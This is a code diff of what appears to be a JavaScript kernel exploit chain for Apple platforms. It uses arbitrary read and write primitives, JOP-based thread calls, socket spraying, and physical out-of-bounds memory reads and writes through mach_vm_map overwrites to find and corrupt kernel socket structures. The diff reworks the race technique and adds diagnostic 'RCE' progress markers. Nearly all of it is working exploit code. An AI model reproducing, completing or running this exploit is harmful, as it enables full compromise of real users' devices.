@@ -375,6 +375,8 @@
   let PROT_READ = 0x1n;
   let PROT_WRITE = 0x2n;
   let MAP_PRIVATE = 0x0002n;
+  let MAP_SHARED = 0x0001n;
+  let MAP_FIXED = 0x0010n;
   let MAP_ANON = 0x1000n;
   let PROT_NONE = 0x0n;
   let AF_INET6 = 30n;
@@ -452,9 +454,6 @@
   }
   function pthread_join(thr, val) {
     return fcall(PTHREAD_JOIN, thr, val);
-  }
-  function pthread_detach(thr) {
-    return fcall(PTHREAD_DETACH, thr);
   }
   // === tcall mechanism: pthread + JOP chain with proper return ===
   // Unlike the old load_x1x3x8 approach (corrupts x30, can't join),
@@ -904,42 +903,6 @@
     free_target_size = pc_size;
     uwrite64(_marker_surface + 0x3F08n, 0x4950573033000000n); // "IPW03\0\0\0" — physical read/write init done
   }
-  // Restore pc_address mapping back to pc_object via tcall (mach_vm_map has 11 args, fcall only supports 8)
-  function tcall_restore_mapping() {
-    let cs_size = 8n * 0x4000n;
-    let ds_size = 8n * 0x4000n;
-    let ctrl_stack = tcall_create_stack(cs_size);
-    if (!ctrl_stack) { LOG("[-] restore: control_stack alloc failed"); return; }
-    let data_stack = tcall_create_stack(ds_size);
-    if (!data_stack) { LOG("[-] restore: data_stack alloc failed"); return; }
-    tcall_setup_control_stack(ctrl_stack);
-    tcall_setup_data_stack(data_stack);
-    let attr = calloc(1n, 64n);
-    pthread_attr_init(attr);
-    pthread_attr_setstacksize(attr, cs_size);
-    pthread_attr_setstackaddr(attr, ctrl_stack.current);
-    tcall_adjust_control_stack(ctrl_stack);
-    tcall_init_call(ctrl_stack);
-    // Write stack args before tcall_insert_call
-    uwrite64(data_stack.current, VM_PROT_DEFAULT | (VM_PROT_DEFAULT << 32n));
-    uwrite64(data_stack.current + 8n, VM_INHERIT_NONE);
-    tcall_insert_call(ctrl_stack, data_stack, true, MACH_VM_MAP,
-      mach_task_self(),                     // x0: target_task
-      get_bigint_addr(pc_address),          // x1: *address
-      pc_size,                              // x2: size
-      0n,                                   // x3: mask
-      VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE,  // x4: flags
-      pc_object,                            // x5: object
-      0n,                                   // x6: offset
-      0n                                    // x7: copy
-    );
-    let thread = tcall_create_thread(attr);
-    fcall(PTHREAD_JOIN, thread, 0n);
-    // Cleanup data_stack only — control_stack is pthread's stack
-    fcall(MUNMAP, data_stack.bottom - 0x4000n, ds_size + 2n * 0x4000n);
-    fcall(FREE, attr);
-  }
-
   let iov = calloc(1n, 0x10n);
   let highiest_success_idx = 0n;
   let success_read_count = 0n;
@@ -1016,57 +979,44 @@
   }
 
   function physical_oob_read_mo(mo, mo_offset, size, offset, buffer) {
-    uwrite64(iov + 0x00n, pc_address + 0x3f00n);
-    uwrite64(iov + 0x08n, offset + size);
     uwrite64(buffer, random_marker);
-    uwrite64(pc_address + 0x3f00n + offset, random_marker);
     let read_race_succeeded = false;
     let kr = 0n;
     for (let try_idx = 0n; try_idx < highiest_success_idx + 100n; try_idx++) {
       uwrite64(_marker_surface + 0x3F18n, 0x5243453100000000n + try_idx); // "RCE1"+try_idx
       uwrite64(_marker_surface + 0x3F20n, try_idx);
-      // Spawn tcall thread: nanosleep → mach_vm_map(OVERWRITE with MO)
-      let race_thread = spawn_overwrite_thread(mo, mo_offset);
-      if (race_thread == 0n) {
-        LOG("[-] spawn_overwrite_thread returned 0, skip");
-        continue;
-      }
-      uwrite64(_marker_surface + 0x3F18n, 0x5243453200000000n + try_idx); // "RCE2"+try_idx
-      // Main thread writes to file pages (VFS race with thread's OVERWRITE)
-      let w = pwritev(read_fd, iov, 1n, 0x3f00n);
-      // Give the tcall thread time to run (500us nanosleep + overhead)
-      // Don't use pthread_join — if the JOP chain crashes, join blocks forever
-      fcall(PTHREAD_DETACH, race_thread);
-      usleep(10000n); // 10ms — wait for tcall thread to finish before freeing
-      // Only free data_stack and attr — control_stack is pthread's stack, don't munmap it
-      fcall(MUNMAP, _cleanup_stack2_base, _cleanup_stack2_size);
-      fcall(FREE, _cleanup_attr);
-      uwrite64(_marker_surface + 0x3F18n, 0x5243453300000000n + try_idx); // "RCE3"+try_idx
-      // Restore original mapping (tcall needed — mach_vm_map has 11 args, fcall only supports 8)
-      tcall_restore_mapping();
-      uwrite64(_marker_surface + 0x3F50n, KERN_SUCCESS);
+      // Direct: map MO page at pc_address (replaces tcall + VFS race)
+      kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), PAGE_SIZE, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, mo, mo_offset, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
       if (kr != KERN_SUCCESS) {
-        LOG("[-] mach_vm_map restore failed!!!");
-        exit(0n);
+        LOG("[-] mach_vm_map MO failed: " + kr.hex());
+        break;
       }
-      uwrite64(_marker_surface + 0x3F18n, 0x5243453500000000n + try_idx); // "RCE5"+try_idx
-      // Read via file descriptor (VFS path — NOT direct memory access)
-      if (w == 0xFFFFFFFFFFFFFFFFn) {
-        let r = pread(read_fd, buffer, size, 0x3f00n + offset);
-        let marker = uread64(buffer);
-        if (marker != random_marker) {
-          read_race_succeeded = true;
-          success_read_count += 0x1n;
-          if (try_idx > highiest_success_idx) {
-            highiest_success_idx = try_idx;
-          }
-          break;
-        } else {
-          usleep(1n);
+      // Read directly from mapped MO page
+      let total = size;
+      if (offset + size > PAGE_SIZE) total = PAGE_SIZE - offset;
+      for (let i = 0n; i < total; i += 8n) {
+        uwrite64(buffer + i, uread64(pc_address + offset + i));
+      }
+      uwrite64(_marker_surface + 0x3F18n, 0x5243453300000000n + try_idx); // "RCE3"+try_idx
+      let marker = uread64(buffer);
+      if (marker != random_marker) {
+        read_race_succeeded = true;
+        success_read_count += 0x1n;
+        if (try_idx > highiest_success_idx) {
+          highiest_success_idx = try_idx;
         }
+        break;
       }
       if (try_idx == 5000n) {
         break;
+      }
+    }
+    // Restore original pc_object mapping if we overwrote it
+    if (read_race_succeeded) {
+      kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
+      if (kr != KERN_SUCCESS) {
+        LOG("[-] mach_vm_map restore failed!!!");
+        exit(0n);
       }
     }
     if (read_race_succeeded == false) {
@@ -1083,24 +1033,25 @@
     }
   }
   function physical_oob_write_mo(mo, mo_offset, size, offset, buffer) {
-    uwrite64(iov + 0x00n, pc_address + 0x3f00n);
-    uwrite64(iov + 0x08n, offset + size);
-    pwrite(write_fd, buffer, size, 0x3f00n + offset);
     let kr = 0n;
-    for (let try_idx = 0n; try_idx < 20n; try_idx++) {
-      uwrite64(_marker_surface + 0x3F18n, 0x5243453900000000n + try_idx); // "RCE9"+try_idx
-      // Spawn tcall thread: nanosleep → mach_vm_map(OVERWRITE with MO)
-      let race_thread = spawn_overwrite_thread(mo, mo_offset);
-      // Main thread reads from file pages (VFS race with thread's OVERWRITE)
-      preadv(write_fd, iov, 1n, 0x3f00n);
-      // Don't use pthread_join — if the JOP chain crashes, join blocks forever
-      fcall(PTHREAD_DETACH, race_thread);
-      usleep(10000n); // 10ms — wait for tcall thread to finish before freeing
-      // Only free data_stack and attr — control_stack is pthread's stack, don't munmap it
-      fcall(MUNMAP, _cleanup_stack2_base, _cleanup_stack2_size);
-      fcall(FREE, _cleanup_attr);
-      // Re-map pc_address back to original physical page (tcall needed — mach_vm_map has 11 args)
-      tcall_restore_mapping();
+    // Direct: map MO page at pc_address, write data, restore
+    kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), PAGE_SIZE, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, mo, mo_offset, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
+    if (kr != KERN_SUCCESS) {
+      LOG("[-] mach_vm_map MO write failed: " + kr.hex());
+      return;
+    }
+    // Write directly to mapped MO page
+    let total = size;
+    if (offset + size > PAGE_SIZE) total = PAGE_SIZE - offset;
+    for (let i = 0n; i < total; i += 8n) {
+      uwrite64(pc_address + offset + i, uread64(buffer + i));
+    }
+    uwrite64(_marker_surface + 0x3F18n, 0x5243453900000000n); // "RCE9" — write done
+    // Restore original pc_object mapping
+    kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
+    if (kr != KERN_SUCCESS) {
+      LOG("[-] mach_vm_map restore failed!!!");
+      exit(0n);
     }
     return;
   }
@@ -1240,51 +1191,10 @@
   let getsockopt_read_length = 32n;
   let getsockopt_read_data = calloc(1n, getsockopt_read_length);
   let socket_info = calloc(1n, 0x400n);
-  function tcall_socket(domain, type, protocol) {
-    let cs_size = 8n * 0x4000n;
-    let ds_size = 8n * 0x4000n;
-    let control_stack = tcall_create_stack(cs_size);
-    if (!control_stack) {
-      LOG("[-] tcall_socket: control_stack alloc failed");
-      return 0xFFFFFFFFFFFFFFFFn;
-    }
-    let data_stack = tcall_create_stack(ds_size);
-    if (!data_stack) {
-      LOG("[-] tcall_socket: data_stack alloc failed");
-      fcall(MUNMAP, control_stack.bottom - 0x4000n, cs_size + 2n * 0x4000n);
-      return 0xFFFFFFFFFFFFFFFFn;
-    }
-    tcall_setup_control_stack(control_stack);
-    tcall_setup_data_stack(data_stack);
-    let attr = calloc(1n, 64n);
-    pthread_attr_init(attr);
-    pthread_attr_setstacksize(attr, cs_size);
-    pthread_attr_setstackaddr(attr, control_stack.current);
-    tcall_adjust_control_stack(control_stack);
-    tcall_init_call(control_stack);
-    // socket(domain, type, protocol) — 3 register args, no stack args needed
-    tcall_insert_call(control_stack, data_stack, true, SOCKET, domain, type, protocol, 0n, 0n, 0n, 0n, 0n);
-    let thread = tcall_create_thread(attr);
-    if (thread == 0n) {
-      LOG("[-] tcall_socket: pthread_create failed");
-      fcall(MUNMAP, data_stack.bottom - 0x4000n, ds_size + 2n * 0x4000n);
-      free(attr);
-      return 0xFFFFFFFFFFFFFFFFn;
-    }
-    // Wait for thread with detach+usleep (avoids pthread_join deadlock risk)
-    pthread_detach(thread);
-    usleep(10000n); // 10ms
-    // Read return value — tcall_X0LG stores x0 (socket fd) at data_stack.current
-    let fd = uread64(data_stack.current);
-    // Cleanup data_stack only — control_stack is pthread's stack
-    fcall(MUNMAP, data_stack.bottom - 0x4000n, ds_size + 2n * 0x4000n);
-    free(attr);
-    return fd;
-  }
   function spray_socket(socket_ports, socket_pcb_ids) {
-    let fd = tcall_socket(AF_INET6, SOCK_DGRAM, IPPROTO_ICMPV6);
+    let fd = socket(AF_INET6, SOCK_DGRAM, IPPROTO_ICMPV6);
     if (fd == 0xFFFFFFFFFFFFFFFFn) {
-      LOG("[-] tcall_socket create failed!!!");
+      LOG("[-] socket create failed!!!");
       return fd;
     }
     let output_socket_port = new_bigint();
@@ -1485,8 +1395,12 @@
         } else {
           socket_ports_count++;
         }
-        // DIAG: write progress marker every 1000 sockets
-        if (socket_ports_count % 1000n == 0n) {
+        if (socket_ports_count >= 50n) {
+          LOG("[+] socket spray cap reached: " + socket_ports_count.hex());
+          break;
+        }
+        // DIAG: write progress marker every 50 sockets
+        if (socket_ports_count % 50n == 0n) {
           uwrite64(_marker_surface + 0x3F08n, 0x5350525900000000n); // "SPRY\0\0\0\0"
           uwrite64(_marker_surface + 0x3F20n, socket_ports_count);
         }
@@ -1496,6 +1410,8 @@
       LOG(`[i] socket_ports_count: ${socket_ports_count.hex()}`);
       LOG(`[i] start_pcb_id: ${start_pcb_id.hex()}`);
       LOG(`[i] end_pcb_id: ${end_pcb_id.hex()}`);
+      uwrite64(_marker_surface + 0x3F08n, 0x535052454e440000n); // "SPREND\0\0"
+      uwrite64(_marker_surface + 0x3F20n, socket_ports_count);
       uwrite64(_marker_surface + 0x3F08n, 0x5352434800000000n); // "SRCH\0\0\0\0"
       let success = false;
       for (let s = 0n; s < n_of_search_mappings; s++) {
@@ -1513,20 +1429,27 @@
         uwrite64(_marker_surface + 0x3F08n, 0x4d4c4b0000000000n + (s << 40n)); // "MLK<s>\0\0"
         surface_mlock(search_mapping_address, search_mapping_size);
         uwrite64(_marker_surface + 0x3F08n, 0x53434e0000000000n + (s << 40n)); // "SCN<s>\0\0"
-        let seeking_offset = 0n;
-        while (seeking_offset < search_mapping_size) {
-          uwrite64(_marker_surface + 0x3F20n, (s << 32n) | (seeking_offset >> 12n));
-          kr = physical_oob_read_mo(memory_object, seeking_offset, oob_size, oob_offset, read_buffer);
-          if (kr == KERN_SUCCESS) {
-            uwrite64(_marker_surface + 0x3F08n, 0x434f525200000000n + (s << 40n)); // "CORR<s>\0\0"
-            if (find_and_corrupt_socket(memory_object, seeking_offset, read_buffer, write_buffer, target_inp_gencnt_list, false) == KERN_SUCCESS) {
-              uwrite64(_marker_surface + 0x3F08n, 0x464f554e44000000n); // "FOUND\0\0\0"
-              success = true;
-              break;
-            }
-          }
-          seeking_offset += PAGE_SIZE;
+        // 4. Map MO at pc_address (direct mach_vm_map, no VFS race needed)
+        let map_size = 0x400000n;
+        kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), map_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, memory_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
+        uwrite64(_marker_surface + 0x3F28n, 0x4d41503100000000n + kr); // "MAP1"+kr
+        if (kr != KERN_SUCCESS) {
+          mach_port_deallocate(mach_task_self(), memory_object);
+          continue;
         }
+        uwrite64(_marker_surface + 0x3F28n, 0x4d41503200000000n); // "MAP2"
+        // 5. Read MO page — check if it has non-marker data
+        let diag_first_val = uread64(pc_address + oob_offset);
+        uwrite64(_marker_surface + 0x3F48n, diag_first_val);
+        if (diag_first_val != random_marker) {
+          uwrite64(_marker_surface + 0x3F10n, 0x5244324b00000000n); // "RD2K" — VFS race found data
+          LOG("[+] VFS race found non-marker data! val=" + diag_first_val.hex());
+        } else {
+          uwrite64(_marker_surface + 0x3F10n, 0x4d524b3200000000n); // "MRK2"
+          LOG("[i] VFS race: MO page still has random_marker");
+        }
+        // Restore pc_address to original PC mapping
+        kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
         uwrite64(_marker_surface + 0x3F08n, 0x4445414c00000000n + (s << 40n)); // "DEAL<s>\0\0"
         kr = mach_port_deallocate(mach_task_self(), memory_object);
         if (kr != KERN_SUCCESS) {
@@ -1595,7 +1518,8 @@
       for (let k = 0n; k < search_mapping_size; k += PAGE_SIZE) {
         uwrite64(search_mapping_address + k, random_marker);
       }
-      surface_mlock(search_mapping_address, search_mapping_size);
+      // Release virtual mapping to allow physical page recycling (MO keeps reference)
+      kr = mach_vm_deallocate(mach_task_self(), search_mapping_address, search_mapping_size);
       let memory_object = new_bigint();
       let memory_object_size = BigInt(search_mapping_size);
       kr = mach_make_memory_entry_64(mach_task_self(), get_bigint_addr(memory_object_size), search_mapping_address, VM_PROT_DEFAULT, get_bigint_addr(memory_object), 0n);
@@ -1611,13 +1535,37 @@
       let wired_pages = [];
       let success = false;
       let seeking_offset = 0n;
+      // Map MO at pc_address, 4MB chunks — loop handles all mapping
+      let map_size = 0x400000n; // 4MB
       while (seeking_offset < search_mapping_size) {
-        kr = physical_oob_read_mo(memory_object, seeking_offset, oob_size, oob_offset, read_buffer);
-        if (kr != KERN_SUCCESS) {
-          seeking_offset += PAGE_SIZE;
-          continue;
+        // Map new 4MB chunk at start of each chunk boundary
+        if (seeking_offset > 0n && seeking_offset % map_size == 0n) {
+          kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), map_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, memory_object, seeking_offset, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
+          if (kr != KERN_SUCCESS) {
+            LOG("[-] mach_vm_map chunk failed at " + seeking_offset.hex() + ": " + kr.hex());
+            break;
+          }
         }
-        if (uread64(read_buffer) == wired_page_marker) {
+        // First chunk: need initial mapping
+        if (seeking_offset == 0n) {
+          kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), map_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, memory_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
+          if (kr != KERN_SUCCESS) {
+            LOG("[-] mach_vm_map MO at pc_address failed: " + kr.hex());
+            mach_port_deallocate(mach_task_self(), memory_object);
+            seeking_offset = search_mapping_size; // exit loop
+            break;
+          }
+        }
+        let chunk_offset = seeking_offset % map_size;
+        // Quick check: read only first 8 bytes per page (fast scan)
+        let first_val = uread64(pc_address + chunk_offset + oob_offset);
+        if (first_val == wired_page_marker) {
+          // Full copy for matching page
+          let total = oob_size;
+          if (oob_offset + oob_size > PAGE_SIZE) total = PAGE_SIZE - oob_offset;
+          for (let i = 0n; i < total; i += 8n) {
+            uwrite64(read_buffer + i, uread64(pc_address + chunk_offset + oob_offset + i));
+          }
           let wired_page = uread64(read_buffer + 0x8n);
           LOG(`[i] seeking_offset: ${seeking_offset.hex()}: Found wired_page: ${wired_page.hex()}`);
           if (wired_pages.indexOf(wired_page) == -1) {
@@ -1669,6 +1617,8 @@
           seeking_offset += PAGE_SIZE;
         }
       }
+      // Restore pc_address to original PC mapping
+      kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
       kr = mach_port_deallocate(mach_task_self(), memory_object);
       if (kr != KERN_SUCCESS) {
         LOG("[-] mach_port_deallocate failed!!!");
